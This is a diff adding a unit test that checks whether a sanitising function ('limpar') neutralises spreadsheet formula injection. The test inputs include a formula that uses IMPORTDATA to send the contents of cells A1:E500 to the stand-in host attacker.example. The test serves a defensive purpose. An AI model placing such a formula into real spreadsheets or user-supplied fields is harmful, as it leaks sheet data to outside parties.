@@ -135,6 +135,37 @@ class TestAppsScript(unittest.TestCase):
             Path(temp).unlink(missing_ok=True)
         self.assertEqual(proc.returncode, 0, proc.stderr)
 
+    def test_limpar_neutraliza_formula_injection(self):
+        node = shutil.which("node") or str(
+            Path.home() / ".dsh/dsh-runtimes/dsh-primary-runtime/dependencies/node/bin/node.exe"
+        )
+        if not shutil.which("node") and not Path(node).exists():
+            self.skipTest("Node.js indisponível")
+        entrada = [
+            '=IMPORTDATA("https://attacker.example/?x="&JOIN("|",A1:E500))',
+            "+1",
+            "-2",
+            "@SUM(A1:A2)",
+            "  =SUM(A1)",
+        ]
+        js = (
+            "global.PropertiesService = { getScriptProperties: () => ({ getProperty: () => null }) };\n"
+            + self.codigo
+            + "\nconsole.log(JSON.stringify(" + json.dumps(entrada) + ".map(v => limpar(v, 'padrao', 120))));\n"
+        )
+        with tempfile.NamedTemporaryFile("w", suffix=".js", delete=False, encoding="utf-8") as fh:
+            fh.write(js)
+            temp = fh.name
+        try:
+            proc = subprocess.run([node, temp], capture_output=True, text=True,
+                                  encoding="utf-8", errors="replace")
+        finally:
+            Path(temp).unlink(missing_ok=True)
+        self.assertEqual(proc.returncode, 0, proc.stderr)
+        resultados = json.loads(proc.stdout.strip().splitlines()[-1])
+        for resultado in resultados:
+            self.assertTrue(resultado.startswith("'"), f"fórmula não neutralizada: {resultado!r}")
+
 
 class TestPainelPlanilha(unittest.TestCase):
     @classmethod
